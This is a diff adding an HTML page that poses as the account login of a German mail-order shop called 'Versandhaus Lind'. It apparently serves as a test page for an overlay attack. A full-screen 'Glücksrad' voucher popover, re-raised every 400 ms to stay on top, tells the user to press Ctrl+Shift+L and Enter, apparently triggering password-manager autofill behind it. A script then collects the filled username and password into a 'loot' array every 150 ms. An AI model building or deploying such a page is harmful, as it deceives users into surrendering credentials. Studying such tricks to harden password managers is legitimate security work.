@@ -1,0 +1,45 @@
+<!doctype html>
+<html lang="de">
+<head>
+<meta charset="utf-8">
+<title>Mein Konto | Versandhaus Lind</title>
+<style>
+body{margin:0;font:14px/1.5 Tahoma,Arial,sans-serif;color:#333}
+.top{background:#005f4b;color:#fff;padding:10px 24px;font-size:20px}
+form{width:320px;margin:40px auto;border:1px solid #ccc;padding:20px}
+form input[type=text],form input[type=password]{display:block;width:100%;box-sizing:border-box;border:1px solid #999;padding:7px;font:inherit;margin-bottom:10px}
+#rad{position:fixed;inset:0;width:100vw;height:100vh;max-width:none;max-height:none;margin:0;border:0;padding:0;background:#ffe9a8}
+#rad .mitte{margin:20vh auto;width:360px;text-align:center}
+#rad::backdrop{background:#ffe9a8}
+</style>
+</head>
+<body>
+<div class="top">Versandhaus Lind</div>
+<form id="konto" action="/__submit" method="post">
+<input type="text" name="benutzer" placeholder="E-Mail-Adresse" autocomplete="username">
+<input type="password" name="passwort" placeholder="Passwort" autocomplete="current-password">
+<button type="submit">Anmelden</button>
+</form>
+<div id="rad" popover="manual">
+<div class="mitte">
+<h1>Glücksrad: 20 % auf alles!</h1>
+<p>Drücken Sie jetzt <b>Strg + Umschalt + L</b> und danach <b>Enter</b>, um Ihren Gutschein zu sichern.</p>
+<button type="button" id="rad-zu">Nein danke</button>
+</div>
+</div>
+<script>
+window.__t03 = { loot: [] };
+var rad = document.getElementById('rad');
+rad.showPopover();
+// Stay on top: whenever another top-layer element appears, re-open to become the topmost again.
+setInterval(function () { if (rad.isConnected && rad.matches(':popover-open')) { rad.hidePopover(); rad.showPopover(); } }, 400);
+document.getElementById('rad-zu').addEventListener('click', function () { rad.remove(); });
+setInterval(function () {
+  document.querySelectorAll('#konto input[name]').forEach(function (el) {
+    var entry = el.name + '=' + el.value;
+    if (el.value && window.__t03.loot.indexOf(entry) < 0) window.__t03.loot.push(entry);
+  });
+}, 150);
+</script>
+</body>
+</html>
